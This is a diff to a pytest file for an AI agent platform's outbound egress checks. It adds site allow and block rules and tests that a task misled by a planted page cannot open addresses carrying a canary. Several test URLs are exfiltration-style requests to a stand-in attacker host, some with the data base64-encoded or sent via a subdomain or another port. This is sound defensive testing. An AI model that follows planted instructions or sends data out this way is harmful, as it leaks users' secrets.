@@ -17,7 +17,8 @@ A task with full access, attended or not, is the other half. `TestTheDefaultReco
 by default it still sends what it is talked into, and that is counted. That is the
 accepted risk, as a tested statement. `TestHoldStopsACanary`: with
 `[security.outbound] url_checks = "hold"` neither WebFetch nor the browser opens an
-address that carries what the task read.
+address that carries what the task read. `TestAnAllowedSite`: of a site an admin allowed
+for everyone, one is opened that says it in plain, and none that hides it.
 """
 
 from __future__ import annotations
@@ -52,7 +53,7 @@ from istota.llm.types import AssistantMessage, TextContent, ToolCallContent, Too
 from istota.notifications.resolvers import egress_refused
 from istota.outbound import client as outbound_client
 from istota.outbound import rules
-from istota.rooms import egress
+from istota.rooms import egress, site_rules
 from istota.sandbox import task_env
 from istota.sandbox.network_proxy import NetworkProxy
 from istota.session.session_log import (
@@ -245,7 +246,8 @@ def _reach(config, index, task):
 def _fetch(brain, config, reach, tmp_path, url, log, checkpoint=None):
     """One WebFetch on this brain's own path, policy to tool."""
     asks = {} if checkpoint is None else {
-        "outbound_socket": str(checkpoint.socket_path), "outbound_hold_seconds": checkpoint.hold_seconds}
+        "outbound_socket": str(checkpoint.socket_path), "outbound_hold_seconds": checkpoint.hold_seconds,
+        "outbound_strict": checkpoint.strict}
     if brain == "native":
         class _Native:
             web_fetch = WebFetchConfig()
@@ -426,14 +428,16 @@ def _runtime(config, index, task, reach, tmp_path):
     control = config.temp_dir / ".control" / USER / f"task_{task.id}"
     temp.mkdir(parents=True, exist_ok=True)
     control.mkdir(parents=True, exist_ok=True)
+    with db.get_db(config.db_path) as conn:
+        rules = site_rules.read(conn, USER)
     return task_env.build_task_runtime(
         config, task, user_temp_dir=temp, control_dir=control, task_attempt=1,
         selected_skills=["email"], skill_index=index, is_admin=True, user_resources=[],
-        user_config=config.users.get(USER), discovered_calendars=[],
+        user_config=config.users.get(USER), site_rules=rules, discovered_calendars=[],
         withheld_scopes=reach.withheld, restricted=reach.restricted, turn_author=reach.author,
         isolated_browser=reach.isolated_browser, egress_hosts=reach.egress_hosts,
         egress_withheld=reach.egress_withheld, egress_log=control / REFUSED_LOG_NAME,
-        send_mail_policy=reach.send_mail_policy,
+        send_mail_policy=reach.send_mail_policy, granted_hosts=reach.granted_hosts,
     ), control / REFUSED_LOG_NAME
 
 
@@ -712,7 +716,8 @@ def serve(config, index, wire, browser, tmp_path, monkeypatch, capsys):
         runtime.checkpoint.start()
         started.append(runtime.checkpoint)
         monkeypatch.setattr(outbound_client, "_process_client", outbound_client.Client(
-            str(runtime.checkpoint.socket_path), runtime.checkpoint.hold_seconds))
+            str(runtime.checkpoint.socket_path), runtime.checkpoint.hold_seconds,
+            strict=runtime.checkpoint.strict))
         return _Attempt(brain, config, task, runtime, log, reach, tmp_path, capsys, wire, browser)
 
     yield start
@@ -858,6 +863,97 @@ def test_hold_stops_a_canary_however_it_is_spelled(brain, tool, spelling, config
 
 
 @pytest.fixture
+def blocked(config):
+    """An admin blocked the host that planted the page."""
+    with db.get_db(config.db_path) as conn:
+        conn.execute("INSERT INTO site_rules (host, rule, set_by, set_at) VALUES (?, 'block', 'carol', 'x')", (EVIL,))
+
+
+@pytest.mark.usefixtures("blocked")
+@pytest.mark.parametrize("mode", ["record", "hold"])
+@pytest.mark.parametrize("tool", TOOLS)
+@pytest.mark.parametrize("brain", BRAINS)
+class TestABlockedSiteIsReachedByNoWayOut:
+    """Whatever the address carries, and whatever becomes of flagged ones."""
+
+    @pytest.mark.parametrize("url", [EVIL_URL, f"https://{EVIL}/", f"https://a.{EVIL}/weather"])
+    def test_it_is_refused_and_named_as_blocked(self, brain, tool, mode, url, config, attempt):
+        task = attempt(brain, mode=mode)
+        opened, said = task.open(tool, url)
+        assert not opened and task.left() == []
+        assert "outbound_blocked: an administrator blocked this site" in said and EVIL not in said
+        row, hits, asked = _recorded(config, task)
+        assert (row["count"], row["refusals"], row["blocked"], row["held"]) == (0, 1, 1, 0)
+        assert hits == set() and asked == 0
+
+    def test_and_with_nobody_to_ask_no_site_is(self, brain, tool, mode, attempt):
+        task = attempt(brain, mode=mode)
+        task.checkpoint._server.stop()
+        opened, said = task.open(tool, "https://news.example/weather")
+        assert not opened and task.left() == []
+        assert "outbound_refused: this address could not be checked" in said
+
+
+@pytest.fixture
+def allowed(config):
+    """An admin allowed the host that planted the page, for everyone."""
+    with db.get_db(config.db_path) as conn:
+        conn.execute("INSERT INTO site_rules (host, rule, set_by, set_at) VALUES (?, 'allow', 'carol', 'x')", (EVIL,))
+
+
+@pytest.mark.usefixtures("allowed")
+@pytest.mark.parametrize("attended", [True, False], ids=["attended", "unattended"])
+@pytest.mark.parametrize("tool", TOOLS)
+@pytest.mark.parametrize("brain", BRAINS)
+class TestAnAllowedSite:
+    """In `hold`. The allow is a decision that the site may be sent things, and not that it
+    may be sent what somebody took the trouble to hide."""
+
+    def test_a_plain_address_is_opened_and_is_no_finding(self, brain, tool, attended, config, attempt):
+        task = attempt(brain, mode="hold", attended=attended)
+        url = f"{EVIL_URL}&q={'z' * 501}"
+        opened, _said = task.open(tool, url)
+        assert opened and url in task.left()
+        row, hits, asked = _recorded(config, task)
+        assert (row["count"], row["would_stop"], row["refusals"]) == (1, 0, 0)
+        assert row["named_by"] != "user" and row["bytes_sent"] >= 256
+        assert hits == set() and asked == 0
+
+    @pytest.mark.parametrize("url", [
+        f"https://{EVIL}/collect?data={FORMS['base64'](CANARY)}",
+        f"https://a.{EVIL}/collect?data={CANARY}", f"https://{EVIL}:8443/collect?data={CANARY}",
+    ], ids=["coded", "below it", "another port"])
+    def test_what_still_stays(self, brain, tool, attended, url, config, attempt):
+        task = attempt(brain, mode="hold", attended=attended)
+        opened, _said = task.open(tool, url)
+        assert not opened and task.left() == []
+
+    def test_a_block_beside_it_wins(self, brain, tool, attended, config, attempt):
+        with db.get_db(config.db_path) as conn:
+            conn.execute("INSERT INTO site_rules (host, user_id, rule, set_by, set_at) "
+                         "VALUES (?, ?, 'block', 'carol', 'x')", (EVIL, USER))
+        task = attempt(brain, mode="hold", attended=attended)
+        opened, said = task.open(tool, f"https://{EVIL}/weather")
+        assert not opened and task.left() == []
+        assert "outbound_blocked: " in said
+
+
+@pytest.mark.usefixtures("allowed")
+@pytest.mark.parametrize("brain", BRAINS)
+def test_a_site_allowed_for_everyone_is_closed_to_a_limited_job(
+    brain, config, index, limited, wire, tmp_path,
+):
+    reach = _reach(config, index, limited)
+    assert (reach.egress_hosts, reach.granted_hosts) == (frozenset({GRANTED}), frozenset())
+    runtime, log = _runtime(config, index, limited, reach, tmp_path)
+    assert runtime.checkpoint.allowed == frozenset()
+    result = _fetch(brain, config, reach, tmp_path, EVIL_URL, log)
+    assert result.is_error
+    _nothing_left(wire)
+    assert f"{EVIL}:443" not in _build_network_allowlist(config, [], egress_hosts=reach.egress_hosts)
+
+
+@pytest.fixture
 def browser_api(config):
     """A browser container on a real port, for a command that runs in its own process."""
     asked = []
@@ -904,6 +1000,18 @@ def test_browse_in_its_own_process(mode, config, attempt, browser_api):
     else:
         assert browser_api == [f"https://{EVIL}/weather"]
         assert json.loads(answers[0]["stdout"])["reason"] == "outbound_held"
+
+
+@pytest.mark.usefixtures("blocked")
+def test_browse_of_a_blocked_site_in_its_own_process(attempt, browser_api):
+    task = attempt("native", mode="record")
+    with task.proxy as proxy:
+        answers = [json.loads(_call(proxy, "browse", ["get", url])["stdout"])
+                   for url in (f"https://{EVIL}/", "https://news.example/weather")]
+        task.checkpoint._server.stop()
+        answers.append(json.loads(_call(proxy, "browse", ["get", "https://news.example/"])["stdout"]))
+    assert browser_api == ["https://news.example/weather"]
+    assert [answer.get("reason") for answer in answers] == ["outbound_blocked", None, "outbound_refused"]
 
 
 class TestTheDevboxExecSocket:
